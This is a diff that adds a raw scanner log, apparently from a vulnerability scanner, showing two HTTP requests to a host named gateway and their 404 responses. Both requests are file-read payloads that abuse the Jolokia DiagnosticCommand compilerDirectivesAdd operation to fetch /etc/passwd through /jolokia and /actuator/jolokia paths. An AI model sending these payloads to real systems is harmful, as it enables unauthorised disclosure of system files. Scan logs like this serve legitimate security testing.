@@ -1,0 +1,40 @@
+[cluster-5e8b67872304b7f91df6d47344470e5f54143210bdbd0a850ebf74f16254c1bd] Dumped HTTP request for http://gateway:8080/jolokia/exec/com.sun.management:type=DiagnosticCommand/compilerDirectivesAdd/!/etc!/passwd
+
+
+GET /jolokia/exec/com.sun.management:type=DiagnosticCommand/compilerDirectivesAdd/!/etc!/passwd HTTP/1.1
+Host: gateway:8080
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/110.0
+Connection: close
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+
+[cluster-5e8b67872304b7f91df6d47344470e5f54143210bdbd0a850ebf74f16254c1bd] Dumped HTTP response http://gateway:8080/jolokia/exec/com.sun.management:type=DiagnosticCommand/compilerDirectivesAdd/!/etc!/passwd
+
+HTTP/1.1 404 Not Found
+Connection: close
+Content-Length: 221
+Content-Type: application/json
+
+{"timestamp":"2026-12-03T09:41:08.295+00:00","path":"/jolokia/exec/com.sun.management:type=DiagnosticCommand/compilerDirectivesAdd/!/etc!/passwd","status":404,"error":"Not Found","message":null,"requestId":"b208a068-411"}
+[cluster-5e8b67872304b7f91df6d47344470e5f54143210bdbd0a850ebf74f16254c1bd] Dumped HTTP request for http://gateway:8080/actuator/jolokia/exec/com.sun.management:type=DiagnosticCommand/compilerDirectivesAdd/!/etc!/passwd
+
+
+GET /actuator/jolokia/exec/com.sun.management:type=DiagnosticCommand/compilerDirectivesAdd/!/etc!/passwd HTTP/1.1
+Host: gateway:8080
+User-Agent: Mozilla/5.0 (Debian; Linux i686) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36
+Connection: close
+Accept: */*
+Accept-Language: en
+Accept-Encoding: gzip
+
+
+[cluster-5e8b67872304b7f91df6d47344470e5f54143210bdbd0a850ebf74f16254c1bd] Dumped HTTP response http://gateway:8080/actuator/jolokia/exec/com.sun.management:type=DiagnosticCommand/compilerDirectivesAdd/!/etc!/passwd
+
+HTTP/1.1 404 Not Found
+Connection: close
+Content-Length: 230
+Content-Type: application/json
+
+{"timestamp":"2026-12-03T09:41:08.677+00:00","path":"/actuator/jolokia/exec/com.sun.management:type=DiagnosticCommand/compilerDirectivesAdd/!/etc!/passwd","status":404,"error":"Not Found","message":null,"requestId":"532c74ff-423"}
